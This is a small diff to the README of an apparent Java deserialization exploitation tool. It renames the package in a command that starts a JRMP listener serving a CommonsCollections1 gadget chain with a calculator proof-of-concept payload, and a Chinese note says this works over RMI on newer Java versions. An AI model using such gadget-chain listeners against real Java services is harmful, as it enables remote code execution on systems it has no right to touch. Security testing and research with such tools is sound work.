@@ -64,7 +64,7 @@ java -jar JYso-[version].jar -j -i 127.0.0.1
 ```
 
 ```
-java -cp JYso-[version].jar com.qi4l.jndi.exploit.JRMPListener 1099 -g CommonsCollections1 -p calc
+java -cp JYso-[version].jar com.qi4l.jyso.exploit.JRMPListener 1099 -g CommonsCollections1 -p calc
 ```
 
 即可高版本下rmi打gadgat
